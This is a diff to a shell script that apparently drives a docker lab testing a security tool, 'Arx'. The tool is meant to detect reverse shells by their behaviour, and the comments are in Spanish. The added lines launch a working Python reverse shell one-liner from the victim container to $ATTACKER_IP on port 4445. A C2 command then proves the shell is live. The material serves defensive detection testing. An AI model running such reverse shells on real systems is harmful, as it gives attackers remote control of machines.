@@ -55,6 +55,14 @@ docker exec "$VIC" python3 /src/lab/driver.py net-revsh "$ATTACKER_IP" || FAILED
 c2_send "touch /tmp/c2-despues"    # no debe llegar mientras dure el bloqueo
 docker exec "$VIC" python3 /src/lab/driver.py net-revsh-verify "$ATTACKER_IP" || FAILED=1
 
+step "nivel 6b: reverse shell en Python (W3: Arx la reconoce por su comportamiento, no por el nombre)"
+docker exec "$VIC" python3 /src/lab/driver.py release
+docker exec -d "$VIC" python3 -c "import socket,os,pty;s=socket.create_connection(('$ATTACKER_IP',4445));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn('/bin/sh')"
+sleep 2
+c2_send2 "touch /tmp/c2py-antes"   # debe ejecutarse: prueba que la shell es real
+docker exec "$VIC" python3 /src/lab/driver.py net-revsh-py "$ATTACKER_IP" || FAILED=1
+docker exec "$VIC" python3 /src/lab/driver.py release
+
 step "niveles 4, 5, 7, 8 y 9 en la víctima"
 docker exec "$VIC" python3 /src/lab/driver.py levels || FAILED=1
 
